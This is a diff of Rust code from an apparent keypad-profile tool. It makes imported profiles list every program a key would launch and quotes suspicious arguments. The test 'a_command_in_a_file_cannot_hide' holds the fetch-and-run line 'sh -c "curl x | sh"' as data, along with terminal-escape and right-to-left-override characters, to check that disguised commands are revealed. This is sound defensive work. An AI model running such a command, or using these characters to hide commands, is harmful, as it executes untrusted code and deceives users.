@@ -1,12 +1,12 @@
 //! A profile as a file of its own, to take it to another machine.
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 
 use serde::{Deserialize, Serialize};
 
 use crate::config::{Config, ConfigError, write_toml};
 use crate::edit::Refusal;
-use crate::model::{Macro, Profile, referenced_macro_names};
+use crate::model::{BindAction, Macro, NagaProfile, Profile, referenced_macro_names};
 use crate::names::{MacroName, ProfileName};
 
 const FORMAT: &str = "tartarust-profile";
@@ -19,6 +19,45 @@ pub struct Bundle {
     pub name: ProfileName,
     pub profile: Profile,
     pub macros: BTreeMap<MacroName, Macro>,
+}
+
+/// What a file brings that somebody else may have written.
+#[derive(Debug, Clone, PartialEq)]
+pub struct Import {
+    pub bundles: Vec<Bundle>,
+    /// Only profiles of the keypad can be imported, so these of the Naga are not.
+    pub left_out: Vec<ProfileName>,
+}
+
+impl Import {
+    /// Every program that a key would start, with its arguments. An argument that could be read in more
+    /// than one way, or that could change the look of a terminal, is quoted.
+    pub fn commands(&self) -> BTreeSet<String> {
+        let profiles = self.bundles.iter().map(|bundle| &bundle.profile);
+        let actions =
+            profiles.flat_map(|profile| profile.base.values().chain(profile.hypershift.values()));
+        let commands = actions.filter_map(|action| match action {
+            BindAction::LaunchProgram { command } => Some(command),
+            _ => None,
+        });
+        let is_plain = |character: char| {
+            character.is_ascii_alphanumeric() || "-_./:=@%+,~".contains(character)
+        };
+        let show = |argument: &String| match !argument.is_empty() && argument.chars().all(is_plain)
+        {
+            true => argument.clone(),
+            false => format!("{argument:?}"),
+        };
+        commands
+            .map(|command| command.iter().map(show).collect::<Vec<_>>().join(" "))
+            .collect()
+    }
+
+    /// They type keys, but start no program by themselves.
+    pub fn macro_names(&self) -> BTreeSet<&MacroName> {
+        let bundles = self.bundles.iter();
+        bundles.flat_map(|bundle| bundle.macros.keys()).collect()
+    }
 }
 
 #[derive(Serialize, Deserialize)]
@@ -65,7 +104,7 @@ impl Bundle {
 }
 
 /// Reads an exported profile, or every profile of a config file.
-pub fn parse(text: &str) -> Result<Vec<Bundle>, String> {
+pub fn parse(text: &str) -> Result<Import, String> {
     #[derive(Deserialize)]
     struct Envelope {
         format: Option<String>,
@@ -80,9 +119,14 @@ pub fn parse(text: &str) -> Result<Vec<Bundle>, String> {
             other => other.to_string(),
         })?;
         let names = config.tartarus.profiles.keys();
-        return names
-            .map(|name| Bundle::of(&config, name).map_err(|refusal| refusal.to_string()))
-            .collect();
+        let bundles: Result<_, Refusal> = names.map(|name| Bundle::of(&config, name)).collect();
+        // Every config has at least an empty one.
+        let naga_profiles = config.naga.profiles.iter();
+        let left_out = naga_profiles.filter(|(_, profile)| **profile != NagaProfile::default());
+        return Ok(Import {
+            bundles: bundles.map_err(|refusal| refusal.to_string())?,
+            left_out: left_out.map(|(name, _)| name.clone()).collect(),
+        });
     };
 
     if format != FORMAT {
@@ -97,17 +141,20 @@ pub fn parse(text: &str) -> Result<Vec<Bundle>, String> {
     }
     let file: BundleFile =
         toml::from_str(text).map_err(|error| format!("the exported profile is broken: {error}"))?;
-    Ok(vec![Bundle {
-        name: file.name,
-        profile: file.profile,
-        macros: file.macros,
-    }])
+    Ok(Import {
+        bundles: vec![Bundle {
+            name: file.name,
+            profile: file.profile,
+            macros: file.macros,
+        }],
+        left_out: Vec::new(),
+    })
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
-    use crate::model::{BindAction, MacroStep};
+    use crate::model::MacroStep;
     use tartarust_protocol::control::ControlId;
 
     /// “grind” plays “burst”. Nothing plays “unused”.
@@ -133,16 +180,56 @@ mod tests {
     fn an_exported_profile_brings_the_macros_it_plays() {
         let bundle = Bundle::of(&config(), &"grind".into()).unwrap();
         assert_eq!(bundle.macros.keys().collect::<Vec<_>>(), ["burst"]);
-        assert_eq!(parse(&bundle.to_toml()), Ok(vec![bundle]));
+        let import = parse(&bundle.to_toml()).unwrap();
+        assert_eq!(import.bundles, [bundle]);
         assert!(Bundle::of(&config(), &"gone".into()).is_err());
     }
 
     #[test]
     fn a_config_file_yields_all_its_profiles() {
-        let bundles = parse(&config().to_toml()).unwrap();
-        let names: Vec<_> = bundles.iter().map(|bundle| bundle.name.as_str()).collect();
-        assert_eq!(names, ["default", "grind"]);
-        assert_eq!(bundles[1].macros.len(), 1);
+        let mut config = config();
+        let import = parse(&config.to_toml()).unwrap();
+        let names = import.bundles.iter().map(|bundle| bundle.name.as_str());
+        assert_eq!(names.collect::<Vec<_>>(), ["default", "grind"]);
+        assert_eq!(
+            import.macro_names(),
+            BTreeSet::from([&MacroName::from("burst")])
+        );
+        assert!(import.left_out.is_empty());
+
+        let naga = NagaProfile {
+            linked_app: Some("game".into()),
+            ..NagaProfile::default()
+        };
+        config.naga.profiles.insert("raid".into(), naga);
+        let import = parse(&config.to_toml()).unwrap();
+        assert_eq!(import.left_out, [ProfileName::from("raid")]);
+    }
+
+    #[test]
+    fn a_command_in_a_file_cannot_hide() {
+        let mut config = config();
+        assert!(parse(&config.to_toml()).unwrap().commands().is_empty());
+        let mut launch = |profile: &str, is_base: bool, command: &[&str]| {
+            let command = command.iter().map(ToString::to_string).collect();
+            let action = BindAction::LaunchProgram { command };
+            let profile = config.tartarus.profiles.get_mut(profile).unwrap();
+            let layer = match is_base {
+                true => &mut profile.base,
+                false => &mut profile.hypershift,
+            };
+            layer.insert(ControlId::ThumbButton, action);
+        };
+        launch("default", true, &["sh", "-c", "curl x | sh"]);
+        launch("default", false, &["steam", "--silent"]);
+        launch("grind", false, &["evil", "\u{1b}[2K", "\u{202e}", ""]);
+        let commands = parse(&config.to_toml()).unwrap().commands();
+        let expected = [
+            r#"evil "\u{1b}[2K" "\u{202e}" """#,
+            r#"sh -c "curl x | sh""#,
+            "steam --silent",
+        ];
+        assert_eq!(commands, expected.map(str::to_owned).into());
     }
 
     #[test]
